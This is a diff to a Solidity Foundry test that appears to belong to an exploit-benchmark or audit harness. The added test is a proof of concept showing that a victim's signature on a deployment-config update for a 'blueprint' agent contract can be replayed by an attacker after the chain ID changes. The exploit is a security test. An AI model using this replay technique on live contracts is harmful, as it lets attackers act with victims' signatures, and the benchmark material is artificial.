@@ -1,51 +1,78 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_112_L05_r1 is ExhibitHarness {
-    address constant ALICE = address(0xA11CE);
-    address constant BOB = address(0xB0B);
-    address constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-
-    function _setup() private returns (bytes32 pid, bytes32 reqId) {
-        // Enable mockToken as a payment address; default create-agent cost is 0.
-        blueprint.addPaymentAddress(address(mockToken));
-
-        pid = keccak256("project-alice");
-        string memory proposal = "proposal";
-        string memory serverURL = "app.crestal.network";
-
-        vm.prank(ALICE);
-        reqId = blueprint.createAgentWithToken(pid, proposal, address(0), serverURL, address(mockToken));
-
-        // Worker picks up and submits proof, moving status to GeneratedProof.
-        vm.prank(WORKER);
-        blueprint.submitDeploymentRequest(pid, reqId);
-
-        vm.prank(WORKER);
-        blueprint.submitProofOfDeployment(pid, reqId, "proof1");
-    }
+    address alice;
+    address bob;
+    bytes32 proj;
+    bytes32 req;
+    string constant SERVER = "app.crestal.network";
 
     function exploit() internal override {
-        _victim(ALICE);
-        _attacker(BOB);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
-        (bytes32 pid, bytes32 reqId) = _setup();
+        alice = vm.addr(0xA11CE);
+        bob = address(0xB0B);
+        _victim(alice);
+        _attacker(bob);
+        _protocol(address(blueprint));
 
-        // Bob tries to use the non-signature path with Alice's parameters.
-        bytes memory data = abi.encodeWithSignature(
-            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-            address(mockToken),
-            pid,
-            reqId,
-            "oldConfig"
-        );
+        _setup();
+        _firstUpdate();
+        _submitProof();
+        _replayOnFork();
+    }
 
-        bool ok = _bypass("directUpdateImpersonation", address(blueprint), data);
-        assertTrue(ok, "direct path impersonation failed");
+    function _setup() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+
+        mockToken.mint(alice, 1000e18);
+        vm.prank(alice);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        proj = keccak256("crosschain-project");
+        vm.prank(alice);
+        req = blueprint.createAgentWithToken(proj, "proposal", address(0), SERVER, address(mockToken));
+
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(proj, req);
+    }
+
+    function _firstUpdate() private {
+        string memory cfg = "config-v1";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, cfg, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+
+        vm.prank(bob);
+        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), proj, req, cfg, sig);
+    }
+
+    function _submitProof() private {
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(proj, req, "proof-v1");
+    }
+
+    function _replayOnFork() private {
+        string memory cfg = "config-v1";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, cfg, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+
+        vm.chainId(block.chainid + 1);
+
+        vm.prank(bob);
+        bool ok;
+        try blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), proj, req, cfg, sig) {
+            ok = true;
+        } catch {
+            ok = false;
+        }
+        assertTrue(ok, "cross-chain replay failed");
     }
 }
